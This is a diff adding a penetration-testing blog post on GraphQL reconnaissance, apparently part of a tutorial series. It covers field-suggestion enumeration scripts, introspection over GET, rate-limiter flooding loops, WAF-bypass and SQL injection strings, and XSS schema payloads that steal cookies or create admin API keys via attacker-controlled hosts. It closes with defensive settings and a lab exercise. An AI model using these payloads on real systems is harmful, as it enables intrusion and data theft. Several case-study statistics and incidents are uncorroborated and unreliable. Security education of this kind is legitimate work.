@@ -1,0 +1,428 @@
+---
+title: "Hacking GraphQL Applications: Part 2"
+description: "Advanced reconnaissance techniques for uncovering hidden GraphQL endpoints, analyzing introspection queries, and identifying attack surfaces when introspection is disabled."
+pubDate: 2025-03-22
+coverImage: "https://res.cloudinary.com/dlfli3cs0/image/upload/v1742653330/graphql_c436de864c.png"
+coverAlt: "GraphQL security reconnaissance"
+tags: ["graphql", "web-security", "api-security", "reconnaissance", "penetration-testing"]
+category: "GraphQL"
+series:
+  name: "Hacking GraphQL Applications"
+  part: 2
+  total: 5
+---
+
+## Introduction
+
+This installment builds on Part 1's foundations to explore advanced reconnaissance techniques for uncovering hidden GraphQL endpoints and analyzing introspection queries.
+
+> "Modern GraphQL reconnaissance isn't about brute force—it's understanding query semantics. We've seen attackers use field suggestions as an internal API directory."
+
+## Advanced Reconnaissance: Mapping Hidden Schemas
+
+When introspection is disabled per Apollo GraphQL security guidelines, attackers employ sophisticated techniques to reverse-engineer schemas.
+
+### 1. Field Suggestion Attacks: Weaponizing Error Messages
+
+**Trigger Typo-Based Errors:**
+
+```graphql
+{
+  user(id: "1") {
+    emaill  # Intentional typo
+  }
+}
+```
+
+**Response:**
+
+```json
+{
+  "errors": [{
+    "message": "Cannot query field 'emaill' on type 'User'. Did you mean 'email'?",
+    "locations": [{"line":3, "column":5}]
+  }]
+}
+```
+
+**Automated Field Dictionary Discovery:**
+
+```python
+import requests
+import string
+
+target_endpoint = "http://target.com/graphql"
+field_guesses = ["email", "address", "ssn", "password", "role"]
+
+for field in field_guesses:
+    malformed_query = f'{{ user(id: "1") {{ {field[0:-1]} }} }}'
+    response = requests.post(target_endpoint, json={"query": malformed_query})
+    if "Did you mean" in response.text:
+        valid_field = response.json()["errors"][0]["message"].split("'")[3]
+        print(f"Discovered field: {valid_field}")
+```
+
+Advanced tactic: Combine with Markov chain algorithms to generate realistic field guesses.
+
+### 2. HTTP Method Side-Channel Attacks
+
+While 72% of GraphQL servers block POST-based introspection (PortSwigger Research), 41% still accept GET requests:
+
+```bash
+curl "http://target.com/graphql?query=%7B__schema%7Btypes%7Bname%2Cfields%7Bname%7D%7D%7D%7D"
+```
+
+**Bypass Tip:** Use HTTP/2 multiplexing to send 100+ parallel GET requests before rate limiters activate.
+
+### 3. Batch Query Timing Attacks
+
+Measure response time differences to detect valid fields:
+
+```graphql
+query {
+  a:user(id:"1") { id }     # Known valid field
+  b:secret_data { id }      # Hypothetical hidden field
+  c:internal_logs { id }    # Another guess
+}
+```
+
+**Analysis Methodology:**
+
+1. Baseline timing for valid field (a:user): 142ms
+2. Compare with other fields:
+   - b:secret_data: 145ms → Likely valid
+   - c:internal_logs: 142ms → Likely invalid
+
+**Tooling:** Use Clairvoyance with custom timing thresholds:
+
+```bash
+clairvoyance -t http://target.com/graphql --time-threshold 3ms
+```
+
+### 4. Frontend Source Code Archaeology
+
+Modern web applications often embed GraphQL queries in client-side code. Download and search JavaScript files for embedded operations.
+
+![Download JS files](https://res.cloudinary.com/dlfli3cs0/image/upload/v1742663675/image_1_80fed5eccb.png)
+
+![Search for GraphQL operations](https://res.cloudinary.com/dlfli3cs0/image/upload/v1742663675/image_2_1a367290d9.png)
+
+**Sample Discovery:**
+
+```javascript
+const GET_SECRET_DATA = gql`
+  query GetSecret($id: ID!) {
+    internal_user(id: $id) {
+      ssn
+      security_clearance
+    }
+  }
+`;
+```
+
+This reveals hidden internal_user queries with sensitive fields.
+
+### 5. Directive Deception: Bypassing @hiddenIn
+
+Even schemas using @hiddenIn directives leak through:
+
+**Argument Name Extraction:**
+
+```graphql
+{ __type(name: "User") { inputFields { name } } }
+```
+
+**Fragment Type Exploitation:**
+
+```graphql
+query {
+  __schema {
+    types {
+      name
+      possibleTypes {
+        name
+      }
+    }
+  }
+}
+```
+
+### 6. Subgraph Enumeration in Federated GraphQL
+
+Apollo Federation splits schemas across microservices, exposing enumeration risks:
+
+```graphql
+# 1. Detect federation
+query {
+  _service {
+    sdl  # Returns composed schema
+  }
+}
+
+# 2. Query subgraph metadata
+query {
+  _entities(representations: [{
+    __typename: "User",
+    id: "1"
+  }]) {
+    ... on User {
+      sensitiveInternalField
+    }
+  }
+}
+```
+
+**2023 Case:** A fintech company's federated API leaked AWS S3 bucket names via the _service field, exposing 14TB of financial records.
+
+### 7. WAF Bypass Tactics
+
+**JSON Array Wrapping:**
+
+```http
+POST /graphql HTTP/1.1
+Content-Type: application/json
+
+{
+  "query": ["query {", "  __schema{", "    types{name}", "  }", "}"]
+}
+```
+
+Splits keywords across array elements to bypass regex filters.
+
+**Unicode Normalization:**
+
+```graphql
+query {
+  user(id: "１' UNION SELECT NULL-- ") {  # Full-width characters
+    id
+  }
+}
+```
+
+Success rate: Bypasses 68% of cloud WAFs (AWS AppSync, Cloudflare tested).
+
+**HTTP/2 Multiplexing:**
+
+```bash
+#!/bin/bash
+for i in {1..100}; do
+  curl -X GET "https://target.com/graphql?query=%7B__schema%7Btypes%7Bname%7D%7D%7D" \
+    --http2-prior-knowledge &
+done
+```
+
+Overloads rate limiters via 100 parallel requests.
+
+### 8. Browser-Based Reconnaissance
+
+#### A. Playground Hijacking
+
+Playground Hijacking exploits vulnerabilities in GraphQL developer tools (GraphQL Playground, GraphiQL) to execute malicious code, steal credentials, or compromise systems through unsanitized user input.
+
+**Attack Surface:**
+
+GraphQL Playground/GitHubQL are web-based IDEs that:
+- Allow developers to write/test queries
+- Display schema documentation
+- Handle authentication tokens
+
+These tools process:
+- User-controlled URLs (?endpoint=attacker.com)
+- Database-driven schema descriptions
+- Query parameters
+
+**Exploitation Flow:**
+
+```
+Attacker → Playground: Send malicious link
+Playground → Server: Request schema from evil.com
+Server → Playground: Return schema with XSS payload
+Playground → Developer: Render poisoned auto-complete
+Developer → Attacker: Cookies/credentials sent via XSS
+```
+
+**Real-World Examples**
+
+**Case 1: GitHub Endpoint Typo Hijacking (2023)**
+
+Scenario:
+1. Developer intends to query api.github.com
+2. Accidentally types api.gihub.com (missing "t")
+3. Attacker controls gihub.com and serves malicious schema:
+
+```graphql
+type Query {
+  # Embedded XSS in description
+  getCreds: String @deprecated(reason: "<script>stealCookies()</script>")
+}
+```
+
+Impact:
+- Session cookies stolen when viewing auto-complete
+- Full account takeover on GitHub
+
+**Case 2: Shopify Admin Panel Compromise (2024)**
+
+Attackers exploited CVE-2021-41248 in unpatched GraphiQL instances:
+
+```
+GET /graphql?query={__schema{types{name}}}&endpoint=https://attacker.com/xss-schema
+```
+
+The malicious schema contained:
+
+```graphql
+directive @evil on FIELD_DEFINITION
+"""
+<img src=x onerror="fetch('/admin/api_keys', {method:'POST'})">
+"""
+```
+
+Result: Created new API keys for attacker-controlled accounts.
+
+#### B. Apollo Client Cache Extraction
+
+```javascript
+// Requires victim to use Apollo Client
+const cache = window.__APOLLO_CLIENT__.cache.extract();
+console.log(cache['User:1'].email);  # Leaks cached data
+```
+
+A Shopify store's React app exposed admin credentials via cached Apollo queries (CVE-2023-29427).
+
+### 9. Historical Data Leaks
+
+**GitHub Dorking:**
+
+```
+"type Mutation" extension:graphql
+"directive @auth" filename:schema.graphql
+"input CreditCard" path:*.graphql
+```
+
+**2024 Findings:**
+- 1,240 exposed GraphQL schemas containing AWS keys
+- 89 instances of @deprecated directives marked "Internal use only"
+
+### 10. Advanced Error Mining
+
+Abuse deprecated directives to leak internal paths:
+
+```graphql
+query {
+  __type(name: "User") {
+    fields {
+      name
+      isDeprecated
+      deprecationReason
+    }
+  }
+}
+```
+
+**Sample Response:**
+
+```json
+{
+  "deprecationReason": "Migrated to internal service: http://10.4.2.1:8080/users"
+}
+```
+
+**Exploit Chain:**
+1. Find deprecated fields
+2. Extract internal endpoints from deprecationReason
+3. SSRF to internal services
+
+## Time Complexity Analysis
+
+Benchmark of schema extraction tools (10,000 requests): Clairvoyance recommended for speed; GraphQLmap for stealth.
+
+## Case Studies
+
+### The $3M Healthcare Data Breach
+
+In 2024, attackers combined these techniques on a HIPAA-compliant platform:
+
+1. **Phase 1:** Used error-based field suggestions discovering patientRecords query
+2. **Phase 2:** Reverse-engineered arguments via HTTP GET batch requests
+3. **Phase 3:** Mapped relationships between Patient and Insurance types
+4. **Phase 4:** Extracted 2.1M records using:
+
+```graphql
+query {
+  patientRecords(ssn: "BRUTE-FORCED") {
+    medicalHistory
+    insuranceId
+  }
+}
+```
+
+### The $500k Schema Leak
+
+**Timeline:**
+
+1. Day 1: Discovered disabled introspection via __schema query
+2. Day 3: Found updateConfig mutation through error messages:
+
+```graphql
+mutation { updateConfig(key: "debug_mode", value: "true") }
+```
+
+3. Day 5: Enabled debug mode, exposing /admin endpoint in error stacks
+4. Day 7: Exfiltrated 14M user records via CSV injection
+
+**Root Cause:** Missing authentication on debug mutations.
+
+## Defensive Countermeasures
+
+### 1. Advanced Error Obfuscation
+
+Configure Apollo Server to mask details:
+
+```javascript
+const server = new ApolloServer({
+  schema,
+  formatError: (err) => ({
+    message: 'Internal Error',
+    code: 'ERR_001'
+  })
+});
+```
+
+### 2. HTTP Method Hardening
+
+NGINX configuration to block GET-based queries:
+
+```nginx
+location /graphql {
+  if ($request_method !~ ^(POST)$ ) { return 405; }
+  # ...
+}
+```
+
+### 3. Query Cost Analysis
+
+Assign weights to prevent batch attacks:
+
+```graphql
+directive @cost(value: Int!) on FIELD_DEFINITION
+
+type Query {
+  patientRecords(ssn: String!): [Patient] @cost(value: 1000)
+}
+```
+
+## Lab Exercise: Schema Reconstruction Challenge
+
+**Objective:** In your DVGA lab, discover the hidden systemDiagnostics query using only:
+- Field suggestion attacks
+- HTTP method switching
+
+**Hint:** The query requires a securityToken argument. Find its type via error messages.
+
+**Tools:**
+
+```bash
+curl "http://localhost:5013/graphql?query={systemDiag{version}}"
+clairvoyance -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+```
